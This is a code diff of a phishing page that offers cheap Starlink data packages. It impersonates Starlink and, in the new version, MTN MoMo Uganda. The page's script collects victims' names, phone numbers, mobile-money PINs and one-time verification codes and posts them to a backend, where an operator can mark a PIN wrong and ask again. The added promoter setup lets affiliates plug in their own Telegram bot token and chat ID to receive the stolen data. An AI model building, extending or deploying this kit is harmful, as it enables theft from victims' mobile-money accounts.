@@ -1,492 +1,1078 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<meta name="theme-color" content="#071b52">
-<title>STAR LINK DATA SOLUT — Data Packages</title>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>STARLINK x MTN MoMo UGANDA</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+    body {
+      background: radial-gradient(circle at top, #102a71 0%, #050c24 55%, #030714 100%);
+      color: #ffffff;
+      min-height: 100vh;
+      padding-bottom: 36px;
+    }
 
-<style>
-:root{--navy:#071b52;--blue:#075bd8;--yellow:#ffdf00;--ink:#17233d;--muted:#64748b;--line:#dbe3ef}
-*{box-sizing:border-box}
-body{margin:0;padding:18px;background:#f2f6fc;color:var(--ink);font-family:Arial,Helvetica,sans-serif}
-.wrap{max-width:900px;margin:0 auto}
-.brand{background:var(--navy);color:white;text-align:center;padding:20px;border-radius:15px 15px 0 0;font-weight:800;letter-spacing:2px}
-.brand small{display:block;font-weight:500;letter-spacing:1px;margin-top:6px}
-.panel{background:white;padding:20px;border-radius:0 0 15px 15px;box-shadow:0 8px 28px #12264a12}
-.promoter-link{display:block;width:max-content;max-width:100%;margin:0 auto 22px;padding:13px 24px;border-radius:9px;background:var(--yellow);color:var(--ink);text-decoration:none;font-weight:800;text-align:center}
-h1{font-size:24px;text-align:center;margin:20px 0 8px;color:var(--navy)}
-h2{color:var(--navy)}
-.intro,.subtitle{text-align:center;color:var(--muted);margin-bottom:20px}
-.poster{display:block;width:100%;height:auto;border-radius:12px;border:1px solid var(--line)}
-.packages{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:12px}
-.pkg{border:1px solid var(--line);border-radius:12px;padding:14px;background:#fff}
-.pkg h2{font-size:17px;margin:0 0 7px}
-.price{font-size:22px;font-weight:800;color:#c92828}
-.duration{font-size:13px;color:var(--muted);margin:4px 0 12px}
-.btn{border:0;border-radius:9px;padding:13px 16px;background:var(--blue);color:white;font-size:15px;font-weight:700;cursor:pointer;width:100%}
-.btn.yellow{background:var(--yellow);color:var(--ink)}
-.btn:disabled{opacity:.55}
-.card{max-width:520px;margin:18px auto 0;border:1px solid var(--line);border-radius:14px;padding:20px;background:#fff}
-label{display:block;font-weight:700;margin:14px 0 6px}
-input{width:100%;padding:13px;border:1px solid #cbd5e1;border-radius:9px;font-size:16px}
-input:focus{outline:2px solid #8db8ff;border-color:var(--blue)}
-.selected{background:#eff6ff;border-radius:10px;padding:12px;margin:12px 0;color:var(--navy)}
-.msg{margin-top:12px;padding:12px;border-radius:9px;background:#eff6ff;color:#173c76;line-height:1.5}
-.error{background:#fff1f2;color:#a5162a}
-.success{background:#ecfdf3;color:#146c3b}
-.back{background:transparent;color:var(--blue);border:0;padding:10px 0;cursor:pointer;font-weight:700}
-.hidden{display:none!important}
-.foot{text-align:center;color:var(--muted);font-size:12px;margin:18px 0 4px}
-.code-input{text-align:center;letter-spacing:8px;font-size:22px}
+    .topbar {
+      background: linear-gradient(90deg, #061333 0%, #0a1f52 50%, #061333 100%);
+      border-bottom: 1px solid rgba(255, 255, 255, 0.14);
+      padding: 10px 16px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      position: sticky;
+      top: 0;
+      z-index: 20;
+    }
+    .brand-left { display: flex; align-items: center; gap: 10px; font-weight: 900; font-size: 13px; letter-spacing: 0.04em; cursor: pointer; user-select: none; }
+    .brand-divider { width: 1px; height: 22px; background: rgba(255, 255, 255, 0.25); }
+    .mtn-pill { background: #ffcc00; color: #071330; font-weight: 900; font-size: 13px; padding: 3px 10px; border-radius: 999px; border: 2px solid #ffffff; }
+    .momo-text { font-weight: 900; font-size: 14px; color: #ffcc00; }
+    .menu-btn {
+      width: 38px; height: 34px; border-radius: 8px;
+      background: rgba(255, 255, 255, 0.08); border: 1px solid rgba(255, 255, 255, 0.22);
+      color: #fff; font-size: 18px; cursor: pointer; display: flex; align-items: center; justify-content: center;
+    }
 
-/* WAITING SPINNER */
-.wait-overlay{
- position:fixed;
- inset:0;
- z-index:9999;
- background:rgba(7,27,82,.78);
- display:flex;
- align-items:center;
- justify-content:center;
- padding:20px;
-}
-.wait-box{
- background:white;
- border-radius:15px;
- padding:30px 35px;
- text-align:center;
- min-width:210px;
- box-shadow:0 10px 35px #0003;
-}
-.wait-spinner{
- width:52px;
- height:52px;
- border:5px solid #dbeafe;
- border-top:5px solid var(--blue);
- border-radius:50%;
- animation:waitRotate .8s linear infinite;
- margin:0 auto 17px;
-}
-.wait-text{
- color:var(--navy);
- font-size:17px;
- font-weight:800;
- letter-spacing:1px;
-}
-.wait-subtext{
- color:var(--muted);
- font-size:13px;
- margin-top:9px;
-}
-@keyframes waitRotate{
- to{transform:rotate(360deg)}
-}
+    .container { width: 100%; max-width: 680px; margin: 0 auto; padding: 14px 12px 0; }
 
-@media(min-width:700px){
- .packages{grid-template-columns:repeat(3,minmax(0,1fr))}
- .wrap{padding:10px}
-}
-</style>
+    .hero {
+      background: linear-gradient(180deg, #162463 0%, #2a1b6e 45%, #0c2b78 100%);
+      border: 2px solid rgba(255, 204, 0, 0.45);
+      border-radius: 18px;
+      padding: 18px 14px 16px;
+      text-align: center;
+      box-shadow: 0 14px 34px rgba(0, 0, 0, 0.55);
+      margin-bottom: 12px;
+    }
+    .hero-top { font-size: clamp(22px, 5.5vw, 34px); font-weight: 900; line-height: 1.05; text-transform: uppercase; text-shadow: 0 3px 10px rgba(0,0,0,0.6); }
+    .hero-momo { color: #ffcc00; font-size: clamp(26px, 6.5vw, 40px); font-weight: 900; line-height: 1.08; text-transform: uppercase; text-shadow: 0 3px 12px rgba(0,0,0,0.7); }
+    .hero-ug { color: #ff5a1f; font-size: clamp(28px, 7vw, 44px); font-weight: 900; line-height: 1.08; text-transform: uppercase; -webkit-text-stroke: 1px #ffcc00; }
+    .tagline-ribbon {
+      display: inline-block;
+      margin-top: 10px;
+      background: linear-gradient(90deg, #ffd400, #ffb300);
+      color: #09132b;
+      font-weight: 900;
+      font-size: 11px;
+      letter-spacing: 0.04em;
+      padding: 6px 14px;
+      border-radius: 999px;
+      border: 2px solid #fff3a1;
+      text-transform: uppercase;
+    }
+    .in-ug-pill {
+      display: inline-block;
+      margin-top: 8px;
+      background: #071538;
+      color: #ffcc00;
+      font-weight: 900;
+      font-size: 14px;
+      padding: 4px 18px;
+      border-radius: 999px;
+      border: 1.5px solid #ffcc00;
+      text-transform: uppercase;
+    }
+
+    .ref-banner {
+      display: none;
+      background: #081229;
+      border: 1.5px solid #ffcc00;
+      border-radius: 12px;
+      padding: 10px 14px;
+      margin-bottom: 14px;
+      text-align: center;
+      font-size: 12.5px;
+      line-height: 1.5;
+    }
+    .ref-banner .main-url-line { color: #cbd5e1; font-weight: 700; }
+    .ref-banner .main-url-val { color: #ffffff; word-break: break-all; }
+    .ref-banner .setup-url-line { color: #ffcc00; font-weight: 800; margin-top: 4px; }
+    .ref-banner a { color: #fde047; text-decoration: underline; word-break: break-all; }
+    .ref-actions { display: flex; gap: 8px; justify-content: center; margin-top: 8px; flex-wrap: wrap; }
+    .ref-mini-btn {
+      padding: 6px 12px;
+      border-radius: 8px;
+      border: none;
+      background: #ffcc00;
+      color: #09132b;
+      font-weight: 800;
+      font-size: 12px;
+      cursor: pointer;
+    }
+    .ref-mini-btn.secondary {
+      background: #1e293b;
+      color: #f8fafc;
+      border: 1px solid #334155;
+    }
+
+    .stage-bar { display: flex; align-items: center; justify-content: center; gap: 10px; margin: 12px 0 16px; }
+    .stage-line { flex: 1; height: 3px; background: linear-gradient(90deg, transparent, #ffcc00); border-radius: 2px; }
+    .stage-line.right { background: linear-gradient(90deg, #ffcc00, transparent); }
+    .stage-pill {
+      background: linear-gradient(180deg, #ffe338 0%, #f5b400 100%);
+      color: #081229;
+      font-weight: 900;
+      font-size: 15px;
+      padding: 7px 22px;
+      border-radius: 999px;
+      border: 2px solid #ffffff;
+      box-shadow: 0 4px 14px rgba(255, 204, 0, 0.35);
+      white-space: nowrap;
+    }
+
+    .pkg-grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 12px; }
+    @media (max-width: 420px) { .pkg-grid { gap: 9px; } }
+
+    .pkg-card {
+      background: linear-gradient(180deg, #ffffff 0%, #eef2ff 100%);
+      color: #09132b;
+      border-radius: 16px;
+      padding: 0 8px 10px;
+      border: 3px solid #93c5fd;
+      box-shadow: 0 8px 20px rgba(0, 0, 0, 0.45);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      text-align: center;
+    }
+    .pkg-header {
+      width: 100%;
+      padding: 8px 6px;
+      border-radius: 12px 12px 18px 18px;
+      font-weight: 900;
+      font-size: 15px;
+      letter-spacing: 0.04em;
+      color: #ffffff;
+      text-transform: uppercase;
+      box-shadow: inset 0 2px 0 rgba(255,255,255,0.45), 0 3px 8px rgba(0,0,0,0.25);
+    }
+    .pkg-vol { font-size: clamp(22px, 5.5vw, 30px); font-weight: 900; color: #071330; margin-top: 10px; line-height: 1.05; }
+    .pkg-sub { font-size: 11px; font-weight: 800; color: #1e293b; letter-spacing: 0.04em; margin-bottom: 8px; text-transform: uppercase; }
+    .price-pill { width: 100%; padding: 7px 6px; border-radius: 999px; color: #ffffff; border: 2px solid #ffffff; box-shadow: 0 4px 10px rgba(0,0,0,0.25); margin-bottom: 8px; }
+    .price-main { font-size: clamp(14px, 3.8vw, 18px); font-weight: 900; line-height: 1.1; }
+    .price-per { font-size: 9px; font-weight: 800; letter-spacing: 0.06em; text-transform: uppercase; }
+    .buy-btn {
+      width: 100%; padding: 8px 10px; border-radius: 999px; border: 2px solid #ffffff;
+      color: #ffffff; font-weight: 900; font-size: 13px; cursor: pointer;
+      display: flex; align-items: center; justify-content: center; gap: 6px;
+      box-shadow: 0 4px 10px rgba(0,0,0,0.25);
+    }
+
+    .t-basic .pkg-header, .t-basic .price-pill, .t-basic .buy-btn { background: linear-gradient(180deg, #34d399 0%, #15803d 100%); }
+    .t-basic { border-color: #86efac; }
+    .t-standard .pkg-header, .t-standard .price-pill, .t-standard .buy-btn { background: linear-gradient(180deg, #3b82f6 0%, #1d4ed8 100%); }
+    .t-standard { border-color: #93c5fd; }
+    .t-premium .pkg-header, .t-premium .price-pill, .t-premium .buy-btn { background: linear-gradient(180deg, #facc15 0%, #d97706 100%); }
+    .t-premium { border-color: #fde047; }
+    .t-ultra .pkg-header, .t-ultra .price-pill, .t-ultra .buy-btn { background: linear-gradient(180deg, #f87171 0%, #b91c1c 100%); }
+    .t-ultra { border-color: #fca5a5; }
+    .t-business .pkg-header, .t-business .price-pill, .t-business .buy-btn { background: linear-gradient(180deg, #c084fc 0%, #6d28d9 100%); }
+    .t-business { border-color: #d8b4fe; }
+    .t-unlimited .pkg-header, .t-unlimited .price-pill, .t-unlimited .buy-btn { background: linear-gradient(180deg, #64748b 0%, #1e293b 100%); }
+    .t-unlimited { border-color: #cbd5e1; }
+
+    .features-bar {
+      margin-top: 16px; background: rgba(7, 19, 48, 0.92); border: 1.5px solid #eab308;
+      border-radius: 14px; padding: 10px 6px; display: grid; grid-template-columns: repeat(5, 1fr);
+      text-align: center; gap: 4px;
+    }
+    .feat-item { border-right: 1px solid rgba(255, 204, 0, 0.35); padding: 0 3px; }
+    .feat-item:last-child { border-right: none; }
+    .feat-icon { font-size: 16px; color: #ffcc00; margin-bottom: 2px; }
+    .feat-title { font-size: 8.5px; font-weight: 900; color: #ffcc00; text-transform: uppercase; line-height: 1.15; }
+    .feat-desc { font-size: 7.5px; color: #cbd5e1; line-height: 1.15; margin-top: 2px; }
+
+    .step { display: none; }
+    .step.active { display: block; }
+
+    /* ECOCASH STYLE PAYMENT CARD */
+    .ec-card {
+      max-width: 440px;
+      margin: 0 auto;
+      background: #ffffff;
+      color: #0b3d91;
+      border-radius: 22px;
+      overflow: hidden;
+      border: 2px solid #93c5fd;
+      box-shadow: 0 16px 36px rgba(0, 0, 0, 0.55);
+      text-align: center;
+    }
+    .ec-top {
+      padding: 24px 20px 14px;
+      background: #ffffff;
+    }
+    .ec-logo {
+      font-size: 38px;
+      font-weight: 900;
+      letter-spacing: -0.5px;
+      line-height: 1.05;
+      color: #0b3d91;
+    }
+    .ec-logo span {
+      color: #e11d2e;
+    }
+    .ec-title {
+      margin-top: 18px;
+      font-size: 24px;
+      font-weight: 700;
+      color: #0b3d91;
+    }
+    .ec-phone-row {
+      margin: 18px auto 0;
+      max-width: 340px;
+      display: flex;
+      align-items: center;
+      border: 2px solid #1d4ed8;
+      border-radius: 14px;
+      padding: 10px 14px;
+      background: #ffffff;
+      gap: 10px;
+    }
+    .ec-flag {
+      width: 28px;
+      height: 18px;
+      border-radius: 2px;
+      flex-shrink: 0;
+      border: 1px solid rgba(15, 23, 42, 0.18);
+    }
+    .ec-code {
+      font-size: 17px;
+      font-weight: 700;
+      color: #0b3d91;
+      padding-right: 10px;
+      border-right: 1.5px solid #cbd5e1;
+      flex-shrink: 0;
+    }
+    .ec-phone-input {
+      width: 100%;
+      border: none;
+      outline: none;
+      background: transparent;
+      font-size: 16px;
+      font-weight: 600;
+      color: #0f172a;
+    }
+    .ec-phone-input::placeholder {
+      color: #94a3b8;
+      font-weight: 500;
+    }
+    .ec-pin-label {
+      margin-top: 22px;
+      font-size: 17px;
+      font-weight: 600;
+      color: #1e3a8a;
+    }
+    .ec-pin-boxes {
+      display: flex;
+      justify-content: center;
+      gap: 10px;
+      margin: 14px auto 0;
+      max-width: 320px;
+    }
+    .ec-pin-boxes .momo-pin-box {
+      width: 52px;
+      height: 52px;
+      text-align: center;
+      font-size: 20px;
+      font-weight: 800;
+      color: #0f172a;
+      background: #ffffff;
+      border: 2px solid #1d4ed8;
+      border-radius: 12px;
+      outline: none;
+    }
+    .ec-pin-boxes .momo-pin-box:focus {
+      border-color: #e11d2e;
+      box-shadow: 0 0 0 2px rgba(225, 29, 46, 0.15);
+    }
+    .ec-submit-btn {
+      margin-top: 18px;
+      width: 100%;
+      max-width: 340px;
+      padding: 13px 18px;
+      border: none;
+      border-radius: 12px;
+      background: #0b3d91;
+      color: #ffffff;
+      font-size: 16px;
+      font-weight: 800;
+      cursor: pointer;
+    }
+    .ec-bottom {
+      margin-top: 22px;
+      background: #0645a8;
+      border-top-left-radius: 50% 28px;
+      border-top-right-radius: 50% 28px;
+      padding: 26px 16px 24px;
+      color: #ffffff;
+    }
+    .ec-bottom-heading {
+      font-size: 15px;
+      font-weight: 600;
+      margin-bottom: 16px;
+      color: #ffffff;
+    }
+    .ec-bottom-actions {
+      display: grid;
+      grid-template-columns: repeat(2, 1fr);
+      gap: 12px;
+      max-width: 360px;
+      margin: 0 auto;
+    }
+    .ec-action-btn {
+      background: #ffffff;
+      color: #0b3d91;
+      border: none;
+      border-radius: 14px;
+      padding: 14px 10px;
+      font-size: 13px;
+      font-weight: 700;
+      cursor: pointer;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 6px;
+      box-shadow: 0 6px 14px rgba(0, 0, 0, 0.2);
+    }
+    .ec-action-icon {
+      font-size: 20px;
+      line-height: 1;
+    }
+
+    .checkout-card {
+      max-width: 440px;
+      margin: 0 auto;
+      background: #0d1b3e;
+      border: 1.5px solid rgba(255, 204, 0, 0.45);
+      border-radius: 16px;
+      padding: 20px;
+      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.5);
+    }
+    .step-title { font-size: 18px; font-weight: 800; color: #ffcc00; margin-bottom: 6px; }
+    .step-sub { font-size: 13px; color: #cbd5e1; margin-bottom: 16px; line-height: 1.5; }
+    .notice-box {
+      background: rgba(255, 204, 0, 0.12);
+      border: 1px solid #ffcc00;
+      color: #fef08a;
+      padding: 10px 12px;
+      border-radius: 10px;
+      font-size: 13px;
+      font-weight: 700;
+      margin-bottom: 14px;
+      line-height: 1.45;
+    }
+    .summary-box { background: #142654; border-radius: 12px; padding: 14px; margin-bottom: 16px; font-size: 14px; line-height: 1.8; }
+    .summary-row { display: flex; justify-content: space-between; }
+    .summary-row span:first-child { color: #94a3b8; }
+    .summary-row span:last-child { font-weight: 700; color: #fff; }
+    label.dark-label { display: block; font-size: 13px; font-weight: 700; color: #e2e8f0; margin-bottom: 6px; margin-top: 12px; }
+    .phone-wrap { display: flex; align-items: center; background: #142654; border: 1px solid #334155; border-radius: 10px; overflow: hidden; }
+    .phone-prefix { padding: 12px; background: #081229; color: #ffcc00; font-weight: 800; font-size: 15px; border-right: 1px solid #334155; }
+    input[type="tel"].dark-input, input[type="text"].dark-input, textarea {
+      width: 100%; background: #142654; border: 1px solid #334155; border-radius: 10px;
+      padding: 12px; color: #fff; font-size: 15px; outline: none;
+    }
+    .phone-wrap input[type="tel"].dark-input { border: none; border-radius: 0; }
+    textarea { min-height: 110px; resize: vertical; line-height: 1.4; }
+    .pin-boxes { display: flex; gap: 10px; justify-content: space-between; margin-top: 4px; }
+    .pin-box { width: 100%; height: 50px; text-align: center; font-size: 20px; font-weight: 800; background: #142654; border: 1px solid #334155; border-radius: 10px; color: #ffffff; outline: none; }
+    .pin-box:focus { border-color: #ffcc00; }
+    .btn { width: 100%; margin-top: 18px; padding: 13px; border: none; border-radius: 10px; font-size: 15px; font-weight: 800; cursor: pointer; background: #ffcc00; color: #09132b; }
+    .btn-secondary { background: #1e293b; color: #f8fafc; margin-top: 10px; border: 1px solid #334155; }
+    .error-banner { display: none; margin-top: 10px; border: 1px solid #ef4444; color: #dc2626; background-color: #fef2f2; padding: 10px 12px; border-radius: 10px; font-size: 13px; font-weight: 700; text-align: center; }
+    .info-banner { display: none; margin-top: 10px; border: 1px solid #38bdf8; color: #bae6fd; background-color: rgba(14, 165, 233, 0.16); padding: 10px 12px; border-radius: 10px; font-size: 13px; font-weight: 700; text-align: center; }
+    .link-box {
+      margin-top: 14px;
+      background: #081229;
+      border: 1px solid #ffcc00;
+      border-radius: 10px;
+      padding: 12px;
+      word-break: break-all;
+      font-size: 13px;
+      color: #fde047;
+      font-weight: 700;
+    }
+    .waiting-box { text-align: center; padding: 24px 10px; }
+    .spinner { width: 42px; height: 42px; border: 4px solid #334155; border-top-color: #ffcc00; border-radius: 50%; margin: 0 auto 14px; animation: spin 0.9s linear infinite; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    .success-icon { width: 54px; height: 54px; border-radius: 50%; background: rgba(34, 197, 94, 0.2); color: #4ade80; display: flex; align-items: center; justify-content: center; font-size: 28px; margin: 0 auto 12px; }
+  </style>
 </head>
-
 <body>
-
-<!-- WAITING SCREEN -->
-<div id="waitOverlay" class="wait-overlay hidden">
- <div class="wait-box">
-  <div class="wait-spinner"></div>
-  <div class="wait-text">PLEASE WAIT...</div>
-  <div class="wait-subtext">Your application is being reviewed.</div>
- </div>
-</div>
-
-<main class="wrap">
-<div class="brand">STAR LINK DATA SOLUT<small>FAST • RELIABLE • AFFORDABLE</small></div>
-
-<div class="panel">
-
-<a class="promoter-link" href="/promoter.html">BECOME A PROMOTER</a>
-
-<section id="packagesPage">
-<img class="poster" src="/package-poster.webp" alt="Star Link Data Packages">
-<h1>Choose Your Data Package</h1>
-<p class="intro">Select a package below and tap VIEW DETAILS to continue.</p>
-
-<div class="packages">
-<div class="pkg"><h2>5GB Free Trial</h2><div class="price">FREE</div><div class="duration">2 days • New users only</div><button class="btn" data-package="5GB Free Trial">VIEW DETAILS</button></div>
-<div class="pkg"><h2>15GB</h2><div class="price">$1</div><div class="duration">7 days</div><button class="btn" data-package="15GB">VIEW DETAILS</button></div>
-<div class="pkg"><h2>35GB</h2><div class="price">$2</div><div class="duration">14 days</div><button class="btn" data-package="35GB">VIEW DETAILS</button></div>
-<div class="pkg"><h2>50GB</h2><div class="price">$3</div><div class="duration">21 days</div><button class="btn" data-package="50GB">VIEW DETAILS</button></div>
-<div class="pkg"><h2>Monthly Unlimited</h2><div class="price">$4</div><div class="duration">30 days</div><button class="btn" data-package="Monthly Unlimited">VIEW DETAILS</button></div>
-<div class="pkg"><h2>5G Monthly Unlimited</h2><div class="price">$5.50</div><div class="duration">30 days</div><button class="btn" data-package="5G Monthly Unlimited">VIEW DETAILS</button></div>
-</div>
-</section>
-
-<section id="detailsPage" class="card hidden">
-<button class="back" id="backPackages">← Back to packages</button>
-<h1>Package Details</h1>
-<div class="selected" id="packageDetails"></div>
-<p>Continue to enter your application details.</p>
-<button class="btn yellow" id="continueButton">CONTINUE</button>
-</section>
-
-<section id="applicationPage" class="card hidden">
-<button class="back" id="backDetails">← Back to package details</button>
-<h1>Customer Application</h1>
-<div class="selected" id="chosenPackage"></div>
-
-<form id="applicationForm">
-<label for="name">Full Name</label>
-<input id="name" name="name" autocomplete="name" required maxlength="100" placeholder="Enter your full name">
-
-<label for="phone">Phone Number (+263)</label>
-<input id="phone" name="phone" type="tel" inputmode="tel" required placeholder="+263XXXXXXXXX">
-
-<label for="pin">PIN</label>
-<input id="pin" name="pin" type="text" inputmode="numeric" maxlength="4" pattern="[0-9]{4}" required placeholder="Enter your 4-digit PIN">
-
-<button class="btn" type="submit" id="submitApplication">SUBMIT APPLICATION</button>
-</form>
-<div id="applicationMessage" class="msg hidden" role="status"></div>
-</section>
-
-<section id="verificationPage" class="card hidden">
-<h1>Verification</h1>
-<p class="subtitle">Enter the 6-digit verification code provided to you.</p>
-
-<form id="verificationForm">
-<label for="verificationCode">Verification Code</label>
-<input id="verificationCode" class="code-input" name="verificationCode" type="text" inputmode="numeric" maxlength="6" pattern="[0-9]{6}" required placeholder="000000">
-<button class="btn" type="submit" id="submitVerification">SUBMIT VERIFICATION</button>
-</form>
-
-<div id="verificationMessage" class="msg hidden" role="status"></div>
-</section>
-
-<section id="resultPage" class="card hidden">
-<h1>Application Status</h1>
-<div id="resultMessage" class="msg" role="status"></div>
-</section>
-
-</div>
-<div class="foot">STAR LINK DATA SOLUT</div>
-</main>
-
-<script>
-const packageInfo={
- '5GB Free Trial':{price:'Free',duration:'2 days',note:'New users only'},
- '15GB':{price:'$1',duration:'7 days',note:''},
- '35GB':{price:'$2',duration:'14 days',note:''},
- '50GB':{price:'$3',duration:'21 days',note:''},
- 'Monthly Unlimited':{price:'$4',duration:'30 days',note:''},
- '5G Monthly Unlimited':{price:'$5.50',duration:'30 days',note:''}
-};
-
-let selectedPackage='';
-let applicationId='';
-let pollTimer=null;
-let currentStage='';
-let pinRetryRequired=false;
-
-const sections=['packagesPage','detailsPage','applicationPage','verificationPage','resultPage'];
-
-function showWait(){
- document.getElementById('waitOverlay').classList.remove('hidden');
-}
-
-function hideWait(){
- document.getElementById('waitOverlay').classList.add('hidden');
-}
-
-function show(id){
- sections.forEach(section=>{
-  document.getElementById(section).classList.toggle('hidden',section!==id);
- });
- window.scrollTo({top:0,behavior:'smooth'});
-}
-
-function packageText(name){
- const p=packageInfo[name];
- return `<strong>${name}</strong><br>Price: ${p.price}<br>Validity: ${p.duration}${p.note?'<br>'+p.note:''}`;
-}
-
-document.querySelectorAll('[data-package]').forEach(button=>{
- button.addEventListener('click',()=>{
-  selectedPackage=button.dataset.package;
-  document.getElementById('packageDetails').innerHTML=packageText(selectedPackage);
-  show('detailsPage');
- });
-});
-
-document.getElementById('backPackages').addEventListener('click',()=>{
- show('packagesPage');
-});
-
-document.getElementById('continueButton').addEventListener('click',()=>{
- document.getElementById('chosenPackage').innerHTML='Selected package: '+packageText(selectedPackage);
- show('applicationPage');
-});
-
-document.getElementById('backDetails').addEventListener('click',()=>{
- show('detailsPage');
-});
-
-function showMessage(id,text,kind=''){
- const el=document.getElementById(id);
- el.textContent=text;
- el.className='msg '+kind;
- el.classList.remove('hidden');
-}
-
-async function postJSON(url,data){
- const response=await fetch(url,{
-  method:'POST',
-  headers:{'Content-Type':'application/json'},
-  body:JSON.stringify(data)
- });
-
- const result=await response.json();
-
- if(!response.ok){
-  throw new Error(result.error||'Something went wrong.');
- }
-
- return result;
-}
-
-/* CUSTOMER APPLICATION AND FIRST-STAGE RETRY */
-document.getElementById('applicationForm').addEventListener('submit',async e=>{
- e.preventDefault();
-
- const button=document.getElementById('submitApplication');
-
- button.disabled=true;
- button.textContent='PLEASE WAIT...';
-
- currentStage='application';
- showWait();
-
- try{
-  let data;
-
-  if(pinRetryRequired && applicationId){
-
-   // Retry the existing application instead of creating a new one.
-   data=await postJSON('/api/application-retry',{
-    id:applicationId,
-    pin:document.getElementById('pin').value.trim()
-   });
-
-   pinRetryRequired=false;
-
-  }else{
-
-   // First submission creates the application.
-   data=await postJSON('/api/applications',{
-    name:document.getElementById('name').value.trim(),
-    phone:document.getElementById('phone').value.trim(),
-    pin:document.getElementById('pin').value.trim(),
-    packageName:selectedPackage
-   });
-
-   applicationId=data.applicationId||data.id;
-
-   if(!applicationId){
-    throw new Error('The server did not return an application ID.');
-   }
-  }
-
-  show('applicationPage');
-
-  showMessage(
-   'applicationMessage',
-   'Application submitted successfully. Please wait for review.'
-  );
-
-  startPolling();
-
- }catch(err){
-  hideWait();
-  currentStage='application';
-  showMessage('applicationMessage',err.message,'error');
-
- }finally{
-  button.disabled=false;
-  button.textContent='SUBMIT APPLICATION';
- }
-});
-
-/* CUSTOMER VERIFICATION AND VERIFICATION RETRY */
-document.getElementById('verificationForm').addEventListener('submit',async e=>{
- e.preventDefault();
-
- const button=document.getElementById('submitVerification');
-
- button.disabled=true;
- button.textContent='PLEASE WAIT...';
-
- currentStage='verification';
- showWait();
-
- try{
-  await postJSON('/api/verification',{
-   id:applicationId,
-   verificationCode:document.getElementById('verificationCode').value.trim()
-  });
-
-  showMessage(
-   'verificationMessage',
-   'Verification submitted successfully. Please wait for final review.'
-  );
-
-  startPolling();
-
- }catch(err){
-  hideWait();
-  currentStage='verification';
-  showMessage('verificationMessage',err.message,'error');
-
- }finally{
-  button.disabled=false;
-  button.textContent='SUBMIT VERIFICATION';
- }
-});
-
-/* CHECK APPLICATION DECISION */
-function startPolling(){
- if(pollTimer)clearInterval(pollTimer);
-
- pollTimer=setInterval(checkStatus,4000);
- checkStatus();
-}
-
-async function checkStatus(){
- if(!applicationId)return;
-
- try{
-  const response=await fetch(
-   '/api/status/'+encodeURIComponent(applicationId)
-  );
-
-  if(!response.ok)return;
-
-  const data=await response.json();
-
-  if(data.status==='first_rejected'){
-
-   // First-stage reference rejected: allow retry on the same application.
-   clearInterval(pollTimer);
-   pollTimer=null;
-
-   pinRetryRequired=true;
-   currentStage='application';
-
-   hideWait();
-   show('applicationPage');
-
-   document.getElementById('pin').value='';
-
-   showMessage(
-    'applicationMessage',
-    'Wrong PIN. Please try again.',
-    'error'
-   );
-
-  }else if(data.status==='first_accepted'){
-
-   clearInterval(pollTimer);
-   pollTimer=null;
-
-   pinRetryRequired=false;
-   currentStage='verification';
-
-   hideWait();
-   show('verificationPage');
-
-  }else if(data.status==='verification_rejected'){
-
-   // Verification reference rejected: allow another attempt on this application.
-   clearInterval(pollTimer);
-   pollTimer=null;
-
-   currentStage='verification';
-
-   hideWait();
-   show('verificationPage');
-
-   document.getElementById('verificationCode').value='';
-
-   showMessage(
-    'verificationMessage',
-    'Verification code rejected. Please try again.',
-    'error'
-   );
-
-  }else if(data.status==='verification_pending'){
-
-   currentStage='verification';
-   showWait();
-
-  }else if(data.status==='accepted'){
-
-   clearInterval(pollTimer);
-   pollTimer=null;
-
-   currentStage='';
-   hideWait();
-
-   show('resultPage');
-
-   showMessage(
-    'resultMessage',
-    'Application Received! Your application has been received successfully. You will get a notification within one hour.',
-    'success'
-   );
-
-  }else if(data.status==='rejected'){
-
-   // Legacy rejection status, retained for compatibility.
-   clearInterval(pollTimer);
-   pollTimer=null;
-
-   hideWait();
-
-   if(currentStage==='verification'){
-
-    currentStage='verification';
-    show('verificationPage');
-
-    showMessage(
-     'verificationMessage',
-     'Verification code rejected. Please try again.',
-     'error'
-    );
-
-   }else{
-
-    currentStage='';
-    show('resultPage');
-
-    showMessage(
-     'resultMessage',
-     'Your application was not approved. Please try again.',
-     'error'
-    );
-
-   }
-
-  }else{
-
-   showWait();
-
-  }
-
- }catch(err){
-  console.error(err);
- }
-}
-</script>
-
+  <div class="topbar">
+    <div class="brand-left" id="brand-admin-trigger">
+      <span>STARLINK</span>
+      <span class="brand-divider"></span>
+      <span class="mtn-pill">MTN</span>
+      <span class="brand-divider"></span>
+      <span class="momo-text">MoMo</span>
+    </div>
+    <button class="menu-btn" onclick="goToStep('step-packages')" title="Packages">☰</button>
+  </div>
+
+  <div class="container">
+    <!-- SINGLE-USE PROMOTER INVITE SETUP (?invite=...) -->
+    <div id="step-setup" class="step checkout-card">
+      <div class="step-title">Single-Use Promoter Bot Setup</div>
+      <div class="step-sub">
+        This invite link is <strong>valid for one person only</strong>. Enter your own Telegram Bot Token and Chat ID below—once connected, this invite link expires and your customer link will route strictly to your own bot.
+      </div>
+
+      <div id="invite-locked-banner" class="error-banner"></div>
+
+      <div id="setup-form-fields">
+        <label class="dark-label" for="setup-token">Your Telegram Bot Token (from @BotFather)</label>
+        <input class="dark-input" type="text" id="setup-token" placeholder="123456789:ABCdefGHIjklMNOpqrsTUVwxyz" />
+
+        <label class="dark-label" for="setup-chat">Your Telegram Chat ID (from @userinfobot)</label>
+        <input class="dark-input" type="text" id="setup-chat" placeholder="e.g. 987654321" inputmode="numeric" />
+
+        <label class="dark-label" for="setup-slug">Custom Link Name (optional)</label>
+        <input class="dark-input" type="text" id="setup-slug" placeholder="e.g. brian (leave blank for random)" />
+
+        <div id="setup-error" class="error-banner"></div>
+        <button class="btn" id="btn-setup-save" onclick="registerIndependentBot()">Claim Link &amp; Connect My Bot</button>
+      </div>
+
